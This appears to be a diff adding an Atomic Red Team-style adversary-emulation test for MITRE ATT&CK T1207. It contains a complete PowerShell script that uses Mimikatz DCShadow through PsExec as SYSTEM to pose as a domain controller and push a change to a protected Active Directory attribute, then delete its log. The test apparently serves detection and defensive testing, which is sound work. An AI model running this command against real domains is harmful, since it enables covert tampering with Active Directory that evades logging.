@@ -1,0 +1,13 @@
+{
+  "ID": "T1207",
+  "Title": "Rogue Domain Controller",
+  "Description": "This technique covers adversaries registering a rogue domain controller to push malicious Active Directory replication changes, such as via the DCShadow technique, in order to manipulate directory objects and attributes without generating typical logging.",
+  "atomic_tests": [
+    {
+      "title": "DCShadow (Active Directory)",
+      "auto_generated_guid": "0f4c5eb0-98a0-4496-9c3d-656b4f2bc8f6",
+      "description": "Uses Mimikatz's DCShadow method via PsExec to impersonate a domain controller and push a replication change that edits a protected attribute on a target AD object.",
+      "command": "# starting fake DC server, as SYSTEM (required)\n$dc_output_file = \"PathToAtomicsFolder\\..\\ExternalPayloads\\art-T1207-mimikatz-DC.log\"\nRemove-Item $dc_output_file -ErrorAction Ignore\n$mimikatzParam =\"`\"log $dc_output_file`\" `\"lsadump::dcshadow /object:#{object} /attribute:#{attribute} /value:#{value}`\" `\"exit`\"\"\n$dc = Start-Process -FilePath cmd.exe -Verb Runas -ArgumentList \"/c '#{psexec_path}' /accepteula -d -s #{mimikatz_path} $mimikatzParam\"\n\n# wait for fake DC server to be ready...\nStart-Sleep -Seconds 5\n\n# server ready, so trigger replication (push) and wait until it finished\n& \"#{mimikatz_path}\" \"lsadump::dcshadow /push\" \"exit\"\n\nWrite-Host \"`nWaiting for fake DC server to return\"\nWait-Process $dc\n\nWrite-Host \"`nOutput from fake DC server:\"\nGet-Content $dc_output_file\nStart-Sleep 1 # wait a little until the file is not locked anymore so we can actually delete it\nRemove-Item $dc_output_file -ErrorAction Ignore\n\nWrite-Host \"End of DCShadow\"\n"
+    }
+  ]
+}
